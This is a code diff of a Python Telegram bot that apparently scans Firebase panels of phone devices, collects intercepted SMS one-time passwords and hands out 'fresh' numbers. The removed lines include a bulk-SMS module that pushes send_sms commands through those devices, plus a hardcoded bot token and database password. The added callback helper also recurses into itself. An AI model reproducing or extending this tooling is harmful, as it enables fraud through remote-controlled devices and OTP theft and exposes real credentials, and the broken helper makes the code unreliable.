@@ -23,16 +23,13 @@ Ultra-Smooth Heavy-Duty Engine:
 import os
 import re
 import io
-import csv
 import html
 import json
 import time
 import base64
 import asyncio
 import logging
-import zipfile
 import threading
-import xml.etree.ElementTree as ET
 from datetime import datetime, timezone, timedelta
 from typing import Any, Dict, List, Optional, Set, Tuple
 
@@ -45,15 +42,31 @@ from telebot.apihelper import ApiTelegramException
 IST = timezone(timedelta(hours=5, minutes=30))
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 
-BOT_TOKEN = os.getenv(
-    "BOT_TOKEN",
-    os.getenv("TELEGRAM_BOT_TOKEN", "8642694135:AAGQVebkZ0MqrWtCexkdyOg-0Ax17QMCIbM")
-).strip()
-ADMIN_USER_ID = int(os.getenv("ADMIN_ID", os.getenv("ADMIN_USER_ID", "7837935671")))
-DATABASE_URL = os.getenv(
-    "DATABASE_URL",
-    "postgresql://neondb_owner:npg_50dXhxLRAWlk@ep-broad-dream-biz67ihq-pooler.c-5.ap-southeast-1.aws.neon.tech/neondb?sslmode=require"
-).strip()
+
+def _load_local_env():
+    env_path = os.path.join(SCRIPT_DIR, ".env")
+    if not os.path.exists(env_path):
+        return
+    try:
+        with open(env_path, "r", encoding="utf-8") as f:
+            for line in f:
+                s = line.strip()
+                if not s or s.startswith("#") or "=" not in s:
+                    continue
+                k, v = s.split("=", 1)
+                k = k.strip()
+                v = v.strip().strip('"').strip("'")
+                if k and v:
+                    os.environ.setdefault(k, v)
+    except Exception:
+        pass
+
+
+_load_local_env()
+
+BOT_TOKEN = (os.getenv("BOT_TOKEN") or os.getenv("TELEGRAM_BOT_TOKEN") or "").strip()
+ADMIN_USER_ID = int(os.getenv("ADMIN_ID") or os.getenv("ADMIN_USER_ID") or "7837935671")
+DATABASE_URL = (os.getenv("DATABASE_URL") or "").strip()
 
 STORE_FILE = os.path.join(SCRIPT_DIR, "fresh_store.json")
 PANELS_FILE = os.path.join(SCRIPT_DIR, "panels.txt")
@@ -61,7 +74,7 @@ DEVS_FILE = os.path.join(SCRIPT_DIR, "devs.json")
 USED_NUMBERS_FILE = os.path.join(SCRIPT_DIR, "used_fresh_numbers.txt")
 
 if not BOT_TOKEN:
-    raise RuntimeError("BOT_TOKEN / TELEGRAM_BOT_TOKEN missing!")
+    raise RuntimeError("BOT_TOKEN / TELEGRAM_BOT_TOKEN missing! Set it in .env or environment variables.")
 
 # ─── LOGGING ─────────────────────────────────────────────────────────────────
 logging.basicConfig(
@@ -109,10 +122,6 @@ STORE: Dict[str, Any] = {
     "auto_stream": False,          # auto-start live OTP stream right on Extract
     "stream_timeout_min": 15,      # auto-stop idle live streams after N min (0 = never)
     "auto_prewarm": True,          # keep background auto-rescan active
-    "bulk_templates": [
-        {"id": "tpl_1", "name": "Weekend Sale", "body": "Hi {{name}}, enjoy 25% OFF today! Reply STOP to opt-out."},
-        {"id": "tpl_2", "name": "VIP Reward", "body": "Hello {{name}}, exclusive VIP voucher unlocked for {{phone}}! Reply STOP to opt-out."},
-    ],
     "last_chat_id": None,
 }
 
@@ -121,13 +130,8 @@ STORE_SAVE_LOCK = threading.Lock()
 LIVE_LOCK = threading.Lock()
 
 USED_NUMBERS: Set[str] = set()
-BULK_OPT_OUTS: Set[str] = set()
 CLAIMED_POOL: List[Dict[str, Any]] = []
 OTP_VAULT: List[Dict[str, Any]] = []
-SENT_SMS_LOG: List[Dict[str, Any]] = []
-BULK_CAMPAIGNS: List[Dict[str, Any]] = []
-BULK_SCHEDULED_JOBS: List[Dict[str, Any]] = []
-BULK_LAST_REPORT: List[Dict[str, Any]] = []
 RANKED_DEVICES: List[Dict[str, Any]] = []
 ALL_ONLINE_CACHE: List[Dict[str, Any]] = []
 PREWARMED_QUEUE: List[Dict[str, Any]] = []
@@ -152,13 +156,6 @@ SCAN_PROGRESS = {
 }
 
 ACTIVE_STREAMS: Dict[str, Dict[str, Any]] = {}
-BULK_SMS_STATE: Dict[str, Any] = {
-    "running": False,
-    "stop_flag": False,
-    "sent": 0,
-    "failed": 0,
-    "total": 0,
-}
 ENGINE_LOOP: Optional[asyncio.AbstractEventLoop] = None
 ENGINE_THREAD: Optional[threading.Thread] = None
 ENGINE_INSTANCE: Optional["FreshEngine"] = None
@@ -270,6 +267,16 @@ def safe_edit_or_send(chat_id, message_id, text, reply_markup=None, parse_mode="
         except Exception as ex:
             logger.debug(f"edit_message_text exception: {ex}")
     return safe_send_message(chat_id, text, parse_mode=parse_mode, reply_markup=reply_markup)
+
+
+def safe_answer_callback(call, text: Optional[str] = None, show_alert: bool = False):
+    try:
+        if text is not None:
+            safe_answer_callback(call, str(text)[:195], show_alert=show_alert)
+        else:
+            safe_answer_callback(call)
+    except Exception:
+        pass
 
 
 # ─── PARSERS & IST TIMESTAMP ENGINE ──────────────────────────────────────────
@@ -880,7 +887,7 @@ def _import_legacy_local_files():
 
 
 def load_store():
-    global CURRENT_CHAT_ID, CLAIMED_POOL, USED_NUMBERS, OTP_VAULT, SENT_SMS_LOG, BULK_OPT_OUTS, BULK_CAMPAIGNS
+    global CURRENT_CHAT_ID, CLAIMED_POOL, USED_NUMBERS, OTP_VAULT
     loaded_from_db = False
     conn = get_db_connection()
     if conn:
@@ -943,51 +950,10 @@ def load_store():
                         {"phone": r[0], "sender": r[1] or "", "otp": r[2] or "", "body": r[3] or "", "ts_ist": r[4] or ""}
                         for r in orows
                     ]
-
-                cur.execute("""
-                    SELECT from_phone, to_phone, sim_slot, message, panel, status, ts_ist
-                    FROM fresh_sent_sms
-                    ORDER BY id DESC
-                    LIMIT 40;
-                """)
-                srows = cur.fetchall()
-                with DATA_LOCK:
-                    SENT_SMS_LOG = [
-                        {
-                            "from_phone": r[0], "to_phone": r[1], "sim_slot": int(r[2] or 0),
-                            "message": r[3] or "", "panel": r[4] or "", "status": r[5] or "", "ts_ist": r[6] or ""
-                        }
-                        for r in srows
-                    ]
-                cur.execute("SELECT phone FROM fresh_bulk_optouts;")
-                with DATA_LOCK:
-                    BULK_OPT_OUTS = {r[0] for r in cur.fetchall() if r[0]}
-
-                cur.execute("""
-                    SELECT sender_mode, total_targets, sent_count, failed_count, skipped_optout, duration_sec, preview, ts_ist
-                    FROM fresh_bulk_campaigns
-                    ORDER BY id DESC
-                    LIMIT 25;
-                """)
-                brows = cur.fetchall()
-                with DATA_LOCK:
-                    BULK_CAMPAIGNS = [
-                        {
-                            "sender_mode": r[0] or "single",
-                            "total_targets": int(r[1] or 0),
-                            "sent_count": int(r[2] or 0),
-                            "failed_count": int(r[3] or 0),
-                            "skipped_optout": int(r[4] or 0),
-                            "duration_sec": float(r[5] or 0.0),
-                            "preview": r[6] or "",
-                            "ts_ist": r[7] or "",
-                        }
-                        for r in brows
-                    ]
             logger.info(
                 f"✅ Loaded Fresh V6 DB: {len(STORE['panels'])} panels, "
                 f"{len(STORE['custom_filters'])} filters, {len(CLAIMED_POOL)} claimed, "
-                f"{len(OTP_VAULT)} OTPs, {len(SENT_SMS_LOG)} sent SMS, {len(USED_NUMBERS)} used."
+                f"{len(OTP_VAULT)} OTPs, {len(USED_NUMBERS)} used."
             )
         except Exception as e:
             logger.error(f"Error loading DB: {e}")
@@ -1120,110 +1086,6 @@ def persist_otp_vault_hit(phone: str, sender: str, otp: str, body: str, ts_ist: 
                 cur.execute(
                     "INSERT INTO fresh_otp_vault (phone, sender, otp, body, ts_ist) VALUES (%s, %s, %s, %s, %s);",
                     [phone, sender, otp or "", body[:300], ts_ist]
-                )
-            conn.commit()
-        except Exception:
-            pass
-        finally:
-            conn.close()
-
-
-def persist_sent_sms_log(from_phone: str, to_phone: str, sim_slot: int, message: str, panel: str, status: str, ts_ist: str):
-    entry = {
-        "from_phone": from_phone,
-        "to_phone": to_phone,
-        "sim_slot": sim_slot,
-        "message": message[:250],
-        "panel": panel,
-        "status": status,
-        "ts_ist": ts_ist,
-    }
-    with DATA_LOCK:
-        SENT_SMS_LOG.insert(0, entry)
-        if len(SENT_SMS_LOG) > 40:
-            SENT_SMS_LOG[:] = SENT_SMS_LOG[:40]
-    conn = get_db_connection()
-    if conn:
-        try:
-            with conn.cursor() as cur:
-                cur.execute(
-                    """
-                    INSERT INTO fresh_sent_sms (from_phone, to_phone, sim_slot, message, panel, status, ts_ist)
-                    VALUES (%s, %s, %s, %s, %s, %s, %s);
-                    """,
-                    [from_phone, to_phone, int(sim_slot), message[:400], panel, status, ts_ist]
-                )
-            conn.commit()
-        except Exception:
-            pass
-        finally:
-            conn.close()
-
-
-def persist_bulk_optout(phone: str, reason: str = "manual"):
-    ph = clean_phone(phone)
-    if not ph:
-        return False
-    with DATA_LOCK:
-        BULK_OPT_OUTS.add(ph)
-    conn = get_db_connection()
-    if conn:
-        try:
-            with conn.cursor() as cur:
-                cur.execute(
-                    "INSERT INTO fresh_bulk_optouts (phone, reason) VALUES (%s, %s) ON CONFLICT (phone) DO NOTHING;",
-                    [ph, reason[:80]],
-                )
-            conn.commit()
-        except Exception:
-            pass
-        finally:
-            conn.close()
-    return True
-
-
-def clear_bulk_optouts():
-    with DATA_LOCK:
-        BULK_OPT_OUTS.clear()
-    conn = get_db_connection()
-    if conn:
-        try:
-            with conn.cursor() as cur:
-                cur.execute("TRUNCATE TABLE fresh_bulk_optouts;")
-            conn.commit()
-        except Exception:
-            pass
-        finally:
-            conn.close()
-
-
-def persist_bulk_campaign_summary(entry: Dict[str, Any]):
-    with DATA_LOCK:
-        BULK_CAMPAIGNS.insert(0, entry)
-        if len(BULK_CAMPAIGNS) > 25:
-            BULK_CAMPAIGNS[:] = BULK_CAMPAIGNS[:25]
-    conn = get_db_connection()
-    if conn:
-        try:
-            with conn.cursor() as cur:
-                cur.execute(
-                    """
-                    INSERT INTO fresh_bulk_campaigns (
-                        sender_mode, total_targets, sent_count, failed_count,
-                        skipped_optout, duration_sec, preview, ts_ist
-                    )
-                    VALUES (%s, %s, %s, %s, %s, %s, %s, %s);
-                    """,
-                    [
-                        entry.get("sender_mode", "single"),
-                        int(entry.get("total_targets", 0)),
-                        int(entry.get("sent_count", 0)),
-                        int(entry.get("failed_count", 0)),
-                        int(entry.get("skipped_optout", 0)),
-                        float(entry.get("duration_sec", 0.0)),
-                        str(entry.get("preview", ""))[:180],
-                        str(entry.get("ts_ist", "")),
-                    ],
                 )
             conn.commit()
         except Exception:
@@ -1555,34 +1417,6 @@ class FreshEngine:
         await asyncio.sleep(1.0)
         while True:
             try:
-                # Check due scheduled bulk SMS jobs
-                now_ts = time.time()
-                due_jobs = []
-                with DATA_LOCK:
-                    remaining = []
-                    for job in BULK_SCHEDULED_JOBS:
-                        if job.get("run_at", 0) <= now_ts:
-                            due_jobs.append(job)
-                        else:
-                            remaining.append(job)
-                    BULK_SCHEDULED_JOBS[:] = remaining
-                for job in due_jobs:
-                    if not BULK_SMS_STATE.get("running"):
-                        threading.Thread(
-                            target=run_bulk_sms_worker,
-                            args=(
-                                job["chat_id"],
-                                job["target"],
-                                job["targets"],
-                                job["msg_tpl"],
-                                job["sim_slot"],
-                                job["delay_sec"],
-                                job.get("sender_mode", "single"),
-                                job.get("append_opt_out", True),
-                            ),
-                            daemon=True,
-                        ).start()
-
                 if STORE.get("auto_prewarm", True):
                     with DATA_LOCK:
                         panels_cnt = len(STORE.get("panels", []))
@@ -1698,130 +1532,6 @@ class FreshEngine:
         except Exception:
             return 0
 
-    @staticmethod
-    def build_send_sms_payload(to_raw: str, msg_text: str, sim_slot: int = 0, sender_name: str = "") -> dict:
-        to_str = (to_raw or "").strip()
-        c10 = clean_phone(to_str)
-        if c10:
-            raw_num = c10
-            plus_num = f"+91{c10}"
-            num_91 = f"91{c10}"
-        else:
-            raw_num = to_str
-            plus_num = to_str
-            num_91 = to_str
-
-        sim_slot = 1 if int(sim_slot) == 1 else 0
-        sim_num = sim_slot + 1
-        ts_ms = int(time.time() * 1000)
-        cmd_id = f"fotp_{ts_ms}_{sim_num}"
-        sname = (sender_name or "").strip()[:32]
-
-        payload = {
-            "id": cmd_id,
-            "action": "send_sms",
-            "command": "sendSMS",
-            "commands": "sendSMS",
-            "channel": "sms",
-            "type": "sms",
-            "messageType": "SMS",
-            "sendMode": "sms",
-            "to": plus_num,
-            "address": plus_num,
-            "destination": plus_num,
-            "number": plus_num,
-            "phone": plus_num,
-            "phoneNumber": plus_num,
-            "mobile": num_91,
-            "mobNo": num_91,
-            "cleanNumber": raw_num,
-            "cleanPhone": raw_num,
-            "rawNumber": raw_num,
-            "message": msg_text,
-            "body": msg_text,
-            "msg": msg_text,
-            "text": msg_text,
-            "sms": msg_text,
-            "messageText": msg_text,
-            "from": sim_num,
-            "fromSlot": sim_num,
-            "sim": sim_num,
-            "slot": sim_slot,
-            "simSlot": sim_slot,
-            "simIndex": sim_slot,
-            "sim_slot": sim_slot,
-            "isSended": False,
-            "status": "pending",
-            "priority": "high",
-            "timestamp": ts_ms,
-        }
-        if sname:
-            payload["sender"] = sname
-            payload["senderName"] = sname
-            payload["senderId"] = sname
-            payload["broadcastId"] = sname
-        return payload
-
-    async def send_sms_command(self, target: Dict[str, Any], to_raw: str, msg_text: str, sim_slot: int = 0, sender_name: str = "") -> Dict[str, Any]:
-        base, key = _parse_panel_entry(target.get("panel_entry") or target["panel"])
-        cid = str(target["cid"])
-        rk = target.get("root_key") or PANEL_ROOT_CACHE.get(base) or "clients"
-        payload = self.build_send_sms_payload(to_raw, msg_text, sim_slot=sim_slot, sender_name=sender_name)
-
-        # Dispatch across all common panel listener paths concurrently
-        client_patch = {
-            "action": payload,
-            "command": payload,
-            "commands": payload,
-            "sendSms": payload,
-            "send_sms": payload,
-            "smsCommand": payload,
-        }
-        commands_put = dict(payload)
-        commands_put["commands"] = {
-            "from": payload["from"],
-            "isSended": False,
-            "message": msg_text,
-            "to": payload["cleanNumber"],
-        }
-
-        res_codes = await asyncio.gather(
-            self._fb_write_json("PATCH", _fb_url(base, f"{rk}/{cid}.json", key), client_patch),
-            self._fb_write_json("PUT", _fb_url(base, f"commands/{cid}.json", key), commands_put),
-            self._fb_write_json("PUT", _fb_url(base, f"sendSms/{cid}.json", key), payload),
-            return_exceptions=True,
-        )
-        codes = [c if isinstance(c, int) else 0 for c in res_codes]
-        ok = any(c in (200, 201, 204) for c in codes)
-        return {
-            "ok": ok,
-            "codes": {"client": codes[0], "commands": codes[1], "sendSms": codes[2]},
-            "cmd_id": payload["id"],
-            "to": payload["to"],
-            "sim": payload["from"],
-        }
-
-    async def check_sms_delivery_status(self, target: Dict[str, Any]) -> Dict[str, Any]:
-        base, key = _parse_panel_entry(target.get("panel_entry") or target["panel"])
-        cid = str(target["cid"])
-        rk = target.get("root_key") or PANEL_ROOT_CACHE.get(base) or "clients"
-        r1, r2, r3 = await asyncio.gather(
-            self._fb_get_json(_fb_url(base, f"commands/{cid}.json", key), 4.0),
-            self._fb_get_json(_fb_url(base, f"sendSms/{cid}.json", key), 4.0),
-            self._fb_get_json(_fb_url(base, f"{rk}/{cid}/action.json", key), 4.0),
-            return_exceptions=True,
-        )
-        details = []
-        is_sent = False
-        for name, res in (("commands", r1), ("sendSms", r2), ("action", r3)):
-            if isinstance(res, tuple) and res[0] == 200 and isinstance(res[1], dict):
-                d = res[1]
-                sent_flag = bool(d.get("isSended") is True or str(d.get("status", "")).lower() in ("sent", "delivered", "success", "done"))
-                if sent_flag:
-                    is_sent = True
-                details.append(f"{name}: isSended={d.get('isSended')}, status={d.get('status')}")
-        return {"is_sent": is_sent, "details": details}
-
 
 def _run_async(coro, timeout=45):
     if ENGINE_LOOP is None:
@@ -1898,7 +1608,6 @@ def get_reply_keyboard() -> types.ReplyKeyboardMarkup:
         types.KeyboardButton("📂 Panels & Settings")
     )
     markup.add(
-        types.KeyboardButton("📢 Bulk SMS"),
         types.KeyboardButton("⏹ Stop Streams")
     )
     return markup
@@ -2349,492 +2058,6 @@ def dispense_fresh_number(chat_id: int):
     safe_send_message(chat_id, text, parse_mode="HTML", reply_markup=kb)
 
 
-def _read_xlsx_rows(raw_bytes: bytes) -> List[List[str]]:
-    try:
-        import openpyxl  # type: ignore
-        wb = openpyxl.load_workbook(io.BytesIO(raw_bytes), read_only=True, data_only=True)
-        ws = wb.active
-        rows = [["" if c is None else str(c).strip() for c in row] for row in ws.iter_rows(values_only=True)]
-        wb.close()
-        return rows
-    except ImportError:
-        pass
-
-    rows: List[List[str]] = []
-    with zipfile.ZipFile(io.BytesIO(raw_bytes)) as zf:
-        shared_strings: List[str] = []
-        if "xl/sharedStrings.xml" in zf.namelist():
-            root = ET.fromstring(zf.read("xl/sharedStrings.xml"))
-            ns = {"s": "http://schemas.openxmlformats.org/spreadsheetml/2006/main"}
-            for si in root.findall(".//s:si", ns):
-                shared_strings.append("".join(t.text or "" for t in si.findall(".//s:t", ns)))
-        sheets = sorted(n for n in zf.namelist() if n.startswith("xl/worksheets/sheet") and n.endswith(".xml"))
-        if not sheets:
-            return rows
-        sroot = ET.fromstring(zf.read(sheets[0]))
-        ns = {"s": "http://schemas.openxmlformats.org/spreadsheetml/2006/main"}
-        for row_el in sroot.findall(".//s:sheetData/s:row", ns):
-            rvals: List[str] = []
-            for c in row_el.findall("s:c", ns):
-                ct = c.attrib.get("t", "")
-                if ct == "inlineStr":
-                    val_str = "".join(t.text or "" for t in c.findall(".//s:t", ns))
-                else:
-                    vel = c.find("s:v", ns)
-                    val_str = vel.text if (vel is not None and vel.text is not None) else ""
-                    if ct == "s" and val_str.isdigit():
-                        idx = int(val_str)
-                        if 0 <= idx < len(shared_strings):
-                            val_str = shared_strings[idx]
-                rvals.append(val_str.strip())
-            if any(rvals):
-                rows.append(rvals)
-    return rows
-
-
-def extract_bulk_targets_from_bytes(file_name: str, raw_bytes: bytes) -> Tuple[List[Dict[str, str]], int, int, int]:
-    """Parses Excel .xlsx, .csv, or .txt bytes -> (valid_unique, dupes, invalid, skipped_optout)."""
-    ext = (file_name.rsplit(".", 1)[-1] if "." in file_name else "txt").lower()
-    if ext == "xlsx":
-        rows = _read_xlsx_rows(raw_bytes)
-        lines = []
-        for r in rows:
-            if not r:
-                continue
-            p_raw = r[0]
-            nm = r[1] if len(r) > 1 else ""
-            lines.append(f"{p_raw},{nm}" if nm else p_raw)
-        return extract_bulk_targets("\n".join(lines))
-    try:
-        content = raw_bytes.decode("utf-8-sig")
-    except UnicodeDecodeError:
-        content = raw_bytes.decode("latin-1", errors="ignore")
-    return extract_bulk_targets(content)
-
-
-def extract_bulk_targets(raw_text: str) -> Tuple[List[Dict[str, str]], int, int, int]:
-    """Extracts deduplicated valid target numbers (+ optional names) excluding BULK_OPT_OUTS."""
-    seen: Set[str] = set()
-    valid: List[Dict[str, str]] = []
-    dupes = 0
-    invalid = 0
-    skipped_optout = 0
-    with DATA_LOCK:
-        optouts: Set[str] = set()
-
-    for line in (raw_text or "").splitlines():
-        l = line.strip()
-        if not l or l.startswith("#"):
-            continue
-        if "," in l and not any(sep in l for sep in (" ", ";")):
-            parts = [p.strip() for p in l.split(",")]
-            if parts[0].lower() in ("phone", "mobile", "number", "contact", "phone_number"):
-                continue
-            ph = clean_phone(parts[0])
-            if ph:
-                if ph in optouts:
-                    skipped_optout += 1
-                elif ph in seen:
-                    dupes += 1
-                else:
-                    seen.add(ph)
-                    nm = parts[1][:60] if len(parts) > 1 and not clean_phone(parts[1]) else ""
-                    valid.append({"phone": ph, "name": nm})
-                continue
-            invalid += 1
-            continue
-        for tok in re.split(r"[\s,;]+", l):
-            t = tok.strip()
-            if not t or t.lower() in ("phone", "mobile", "number", "name", "contact"):
-                continue
-            if "|" in t:
-                p_part, n_part = t.split("|", 1)
-                ph = clean_phone(p_part)
-                nm = n_part.strip()[:60]
-            else:
-                ph = clean_phone(t)
-                nm = ""
-            if not ph:
-                invalid += 1
-                continue
-            if ph in optouts:
-                skipped_optout += 1
-                continue
-            if ph in seen:
-                dupes += 1
-                continue
-            seen.add(ph)
-            valid.append({"phone": ph, "name": nm})
-    return valid, dupes, invalid, skipped_optout
-
-
-def estimate_sms_segments(text: str) -> Tuple[str, int, int]:
-    msg = text or ""
-    is_ascii = all(ord(c) < 128 for c in msg)
-    char_len = len(msg)
-    if is_ascii:
-        segs = 1 if char_len <= 160 else (char_len + 152) // 153
-        return "GSM-7", char_len, max(1, segs) if char_len > 0 else 0
-    segs = 1 if char_len <= 70 else (char_len + 66) // 67
-    return "Unicode", char_len, max(1, segs) if char_len > 0 else 0
-
-
-def get_online_sender_devices() -> List[Dict[str, Any]]:
-    """Returns deduplicated online Firebase devices already loaded in memory."""
-    seen_keys: Set[Tuple[str, str]] = set()
-    devices: List[Dict[str, Any]] = []
-    with DATA_LOCK:
-        merged = list(RANKED_DEVICES) + list(ALL_ONLINE_CACHE) + list(CLAIMED_POOL)
-    for d in merged:
-        key = (str(d.get("panel", "")), str(d.get("cid", "")))
-        if not key[1] or key in seen_keys:
-            continue
-        seen_keys.add(key)
-        devices.append(dict(d))
-    return devices
-
-
-def get_preloaded_firebase_targets() -> List[Dict[str, str]]:
-    """Extracts unique valid 10-digit phone numbers directly from already-loaded Firebase DB."""
-    seen_ph: Set[str] = set()
-    targets: List[Dict[str, str]] = []
-    for d in get_online_sender_devices():
-        ph = clean_phone(str(d.get("phone", "")))
-        if not ph or ph in seen_ph:
-            continue
-        seen_ph.add(ph)
-        v = d.get("vitality", {}) or {}
-        carrier = str(v.get("carrier") or "").strip()
-        targets.append({"phone": ph, "name": "" if carrier == "N/A" else carrier[:40]})
-    return targets
-
-
-def start_bulk_sms_wizard(
-    chat_id: int,
-    user_id: int,
-    tid: str = "",
-    sim_slot: int = 0,
-    edit_msg_id: Optional[int] = None,
-):
-    if BULK_SMS_STATE.get("running"):
-        kb = types.InlineKeyboardMarkup()
-        kb.add(ib("⏹ Stop Active Bulk SMS", "bulk_stop", "danger"))
-        safe_send_message(chat_id, "⏳ <b>Ek Bulk SMS campaign already chal raha hai!</b>", parse_mode="HTML", reply_markup=kb)
-        return
-
-    online_devs = get_online_sender_devices()
-    if not tid or tid not in TARGET_REGISTRY:
-        if not online_devs:
-            safe_send_message(chat_id, "❌ Firebase DB mein koi online device loaded nahi hai. Pehle <b>🔄 Re-Scan Online</b> karein.", parse_mode="HTML")
-            return
-        tid = register_target(online_devs[0])
-
-    sim_slot = 1 if int(sim_slot) == 1 else 0
-    preloaded_cnt = len(get_preloaded_firebase_targets())
-    set_state(
-        user_id,
-        step="bulk_source",
-        bulk_tid=tid,
-        sim_slot=sim_slot,
-        sender_mode="rotate" if len(online_devs) > 1 else "single",
-        delay_sec=1.0,
-        sender_name="",
-        source_mode="",
-        all_targets=[],
-        targets=[],
-    )
-
-    txt = (
-        "📢 <b>BULK SMS — FIREBASE DB</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"🟢 <b>Online Firebase Devices:</b> <code>{len(online_devs)}</code>\n"
-        f"🗃 <b>Preloaded DB Numbers:</b> <code>{preloaded_cnt}</code>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        "🎯 <b>Step 1 — Mode select karein:</b>\n"
-        "• <b>📱 Single</b> — 1 target number par bhejein\n"
-        "• <b>📢 Bulk</b> — Multiple numbers paste ya `.txt/.csv/.xlsx` upload karein\n"
-        "• <b>🗃 Preloaded (Firebase DB)</b> — Already loaded Firebase DB numbers use karein"
-    )
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(ib("📱 Single", "bulk_src:single", "primary"), ib("📢 Bulk", "bulk_src:bulk", "success"))
-    kb.add(ib(f"🗃 Preloaded ({preloaded_cnt} DB)", "bulk_src:preloaded", "success"))
-    kb.add(ib(f"📜 History ({len(BULK_CAMPAIGNS)})", "bulk_campaigns", "primary"), ib("❌ Cancel", "main_menu", "danger"))
-    safe_edit_or_send(chat_id, edit_msg_id, txt, reply_markup=kb)
-
-
-def _prompt_bulk_sender_name_step(chat_id: int, user_id: int, summary_line: str, edit_msg_id: Optional[int] = None):
-    st = get_state(user_id)
-    st["step"] = "bulk_sender_name"
-    set_state(user_id, **st)
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(ib("⏭ Skip (Default)", "bulk_skip_sender", "primary"), ib("❌ Cancel", "main_menu", "danger"))
-    safe_edit_or_send(
-        chat_id,
-        edit_msg_id,
-        f"{summary_line}\n\n"
-        "🏷 <b>Step 2 — Sender Name likhein:</b>\n"
-        "Example: <code>PROMO</code>, <code>OFFER</code>, <code>ALERT</code>\n"
-        "<i>(Ya Skip dabakar default device sender use karein)</i>",
-        reply_markup=kb,
-    )
-
-
-def _prompt_bulk_message_step(chat_id: int, user_id: int, edit_msg_id: Optional[int] = None):
-    st = get_state(user_id)
-    st["step"] = "bulk_msg"
-    set_state(user_id, **st)
-    sname = st.get("sender_name") or "Default"
-    total_loaded = len(st.get("all_targets", []))
-    kb = types.InlineKeyboardMarkup()
-    kb.add(ib("❌ Cancel", "main_menu", "danger"))
-    safe_edit_or_send(
-        chat_id,
-        edit_msg_id,
-        f"🏷 <b>Sender Name:</b> <code>{html.escape(sname)}</code> | 👥 <b>Loaded:</b> <code>{total_loaded}</code>\n\n"
-        "💬 <b>Step 3 — SMS Message likh kar bhejein:</b>\n"
-        "<i>Optional tags: <code>{{name}}</code>, <code>{{phone}}</code></i>",
-        reply_markup=kb,
-    )
-
-
-def _prompt_bulk_count_step(chat_id: int, user_id: int, edit_msg_id: Optional[int] = None):
-    st = get_state(user_id)
-    st["step"] = "bulk_count"
-    set_state(user_id, **st)
-    total = len(st.get("all_targets", []))
-    kb = types.InlineKeyboardMarkup(row_width=3)
-    btns = []
-    for n in (50, 100, 250, 500):
-        if n < total:
-            btns.append(ib(str(n), f"bulk_cnt:{n}", "primary"))
-    if btns:
-        kb.add(*btns)
-    kb.add(ib(f"✅ ALL ({total})", "bulk_cnt:all", "success"))
-    kb.add(ib("❌ Cancel", "main_menu", "danger"))
-    safe_edit_or_send(
-        chat_id,
-        edit_msg_id,
-        f"🎯 <b>Step 4 — Kitne numbers par bhejna hai?</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"🗃 <b>Total Valid Loaded:</b> <b>{total}</b>\n"
-        f"🏷 <b>Sender Name:</b> <code>{html.escape(st.get('sender_name') or 'Default')}</code>\n\n"
-        f"Neeche se select karein (e.g. <b>100</b> ya <b>ALL</b>) ya custom number type karein:",
-        reply_markup=kb,
-    )
-
-
-def send_bulk_preview_card(chat_id: int, user_id: int, edit_msg_id: Optional[int] = None):
-    st = get_state(user_id)
-    tid = st.get("bulk_tid", "")
-    target = TARGET_REGISTRY.get(tid)
-    targets = st.get("targets", [])
-    msg_tpl = st.get("msg_tpl", "")
-    sim_slot = int(st.get("sim_slot", 0))
-    delay_sec = float(st.get("delay_sec", 1.0))
-    sender_mode = st.get("sender_mode", "rotate")
-    sender_name = st.get("sender_name", "")
-    source_mode = st.get("source_mode", "bulk")
-    if not target or not targets or not msg_tpl:
-        safe_send_message(chat_id, "⚠️ Bulk session expired. Please start again.")
-        return
-
-    online_devs = get_online_sender_devices()
-    sample_name = targets[0].get("name") or "Customer"
-    preview_txt = msg_tpl.replace("{{name}}", sample_name).replace("{{phone}}", targets[0]["phone"]).strip()
-    enc, chars, segs = estimate_sms_segments(preview_txt)
-
-    src_label = {"single": "📱 Single", "bulk": "📢 Bulk List", "preloaded": "🗃 Preloaded Firebase DB"}.get(source_mode, "📢 Bulk")
-    mode_lbl = f"🔀 Rotated ({len(online_devs)} different online devices)" if sender_mode == "rotate" else f"📱 Fixed ({target['phone']})"
-    txt = (
-        "📢 <b>READY TO SEND — CONFIRM MODE</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"📂 <b>Source:</b> <code>{src_label}</code>\n"
-        f"🏷 <b>Sender Name:</b> <code>{html.escape(sender_name or 'Default')}</code>\n"
-        f"🎯 <b>Target Count:</b> <b>{len(targets)}</b> / <code>{len(st.get('all_targets', targets))}</code>\n"
-        f"📡 <b>Device Mode:</b> <code>{html.escape(mode_lbl)}</code>\n"
-        f"📶 <b>Slot:</b> <b>SIM {sim_slot+1}</b> | ⏱ <b>Delay:</b> <code>{delay_sec}s</code> | 📏 <code>{chars} chars ({segs} seg)</code>\n\n"
-        f"💬 <b>Message:</b>\n<blockquote>{html.escape(preview_txt[:320])}</blockquote>\n"
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        "👇 <b>Choose Rotated (diff devices) or Fixed, then Send:</b>"
-    )
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(
-        ib("🔀 Rotated (Diff Devices)", "bulk_setmode:rotate", "success" if sender_mode == "rotate" else "primary"),
-        ib("📱 Fixed (1 Device)", "bulk_setmode:single", "success" if sender_mode == "single" else "primary"),
-    )
-    kb.add(
-        ib("🟢 SIM 1" if sim_slot == 0 else "⚪ SIM 1", "bulk_prev_sim:0", "success" if sim_slot == 0 else "primary"),
-        ib("🟢 SIM 2" if sim_slot == 1 else "⚪ SIM 2", "bulk_prev_sim:1", "success" if sim_slot == 1 else "primary"),
-    )
-    kb.add(
-        ib("⚡ 0.5s", "bulk_delay:0.5", "success" if delay_sec == 0.5 else "primary"),
-        ib("⏱ 1s", "bulk_delay:1.0", "success" if delay_sec == 1.0 else "primary"),
-    )
-    kb.add(
-        ib(f"🚀 SEND NOW ({len(targets)} SMS)", "bulk_launch", "success"),
-        ib("❌ Cancel", "main_menu", "danger"),
-    )
-    safe_edit_or_send(chat_id, edit_msg_id, txt, reply_markup=kb)
-
-
-def run_bulk_sms_worker(
-    chat_id: int,
-    target: Dict[str, Any],
-    targets: List[Dict[str, str]],
-    msg_tpl: str,
-    sim_slot: int,
